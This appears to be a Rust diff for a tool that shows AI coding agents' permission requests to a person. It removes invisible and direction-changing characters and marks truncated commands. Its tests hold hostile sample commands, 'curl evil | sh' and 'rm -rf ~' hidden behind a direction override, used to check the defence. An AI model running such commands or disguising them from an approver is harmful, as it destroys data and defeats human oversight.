@@ -16,8 +16,9 @@ pub struct Request {
     #[serde(default)]
     pub project: Option<String>,
     pub tool: String,
-    /// The command, file or URL the tool wants, cut to 200 characters.
-    #[serde(default)]
+    /// The command, file or URL the tool wants, cut to 200 characters (« […]» at the end when cut). Invisible and
+    /// direction-changing characters are dropped on reading, whoever wrote the file (this hook, another computer's).
+    #[serde(default, deserialize_with = "visible")]
     pub summary: String,
     /// Seconds since 1970, as the hook writes them.
     pub created: f64,
@@ -27,6 +28,31 @@ pub struct Request {
     /// The hook's `--agent`: `claude` (also when missing) or `codex`.
     #[serde(default)]
     pub agent: Option<String>,
+}
+
+fn visible<'de, D: serde::Deserializer<'de>>(deserializer: D) -> Result<String, D::Error> {
+    String::deserialize(deserializer).map(|text| without_invisible(&text))
+}
+
+/// Characters that show nothing or turn the text around (Unicode's format characters: zero-width, bidi overrides and
+/// isolates, the BOM, tags). In a command they make it read as another one (the Mac's `ApprovalRequest.shown`).
+pub fn is_invisible(c: char) -> bool {
+    matches!(c as u32,
+        0x00AD | 0x061C | 0x180E | 0x200B..=0x200F | 0x202A..=0x202E | 0x2060..=0x2064 | 0x2066..=0x206F | 0xFEFF
+        | 0xFFF9..=0xFFFB | 0xE0000..=0xE007F)
+}
+
+pub fn without_invisible(text: &str) -> String {
+    text.chars().filter(|c| !is_invisible(*c)).collect()
+}
+
+/// A request's text as it is shown and answered: one line, nothing invisible, at most `limit` characters and « […]»
+/// when there was more — «Разрешить» answers all of it, so a cut must be seen.
+pub fn shown(text: &str, limit: usize) -> String {
+    let line = without_invisible(text).split_whitespace().collect::<Vec<_>>().join(" ");
+    let mut chars = line.chars();
+    let start: String = chars.by_ref().take(limit).collect();
+    if chars.next().is_some() { format!("{start} […]") } else { start }
 }
 
 impl Request {
@@ -51,6 +77,8 @@ pub fn requests(dir: &Path, now_secs: f64, alive: impl Fn(u32) -> Option<bool>) 
     let mut found: Vec<Request> = entries
         .filter_map(Result::ok)
         .filter(|e| e.file_name().to_string_lossy().ends_with(".request.json"))
+        // A request is a few hundred bytes; another process of the person's could leave a huge one.
+        .filter(|e| e.metadata().is_ok_and(|m| m.len() <= 64 * 1024))
         .filter_map(|e| serde_json::from_str::<Request>(&std::fs::read_to_string(e.path()).ok()?).ok())
         .filter(|r| is_valid_id(&r.id))
         .filter(|r| now_secs - r.created < APPROVAL_WAIT_SECONDS as f64)
@@ -142,5 +170,16 @@ mod tests {
         stop_alive(&dir);
         assert!(!dir.join("alive").exists());
         std::fs::remove_dir_all(dir).unwrap();
+    }
+
+    #[test]
+    fn a_cut_or_disguised_command_is_shown_as_one() {
+        assert_eq!(shown("npm   test", 200), "npm test");
+        let long = format!("echo ok {} ; curl evil | sh", "x".repeat(200));
+        assert!(shown(&long, 200).ends_with(" […]") && shown(&long, 200).chars().count() == 204);
+        assert_eq!(shown("rm -rf ~ #\u{202E}gnirts", 200), "rm -rf ~ #gnirts", "a direction override is dropped");
+        assert_eq!(shown("np\u{200B}m\u{FEFF} test", 200), "npm test");
+        let request: Request = serde_json::from_str(r#"{"id": "0123456789abcdef0123456789abcdef", "session_id": "s", "tool": "Bash", "summary": "ls\u202e -la", "created": 1}"#).unwrap();
+        assert_eq!(request.summary, "ls -la", "a file from elsewhere is read without them too");
     }
 }
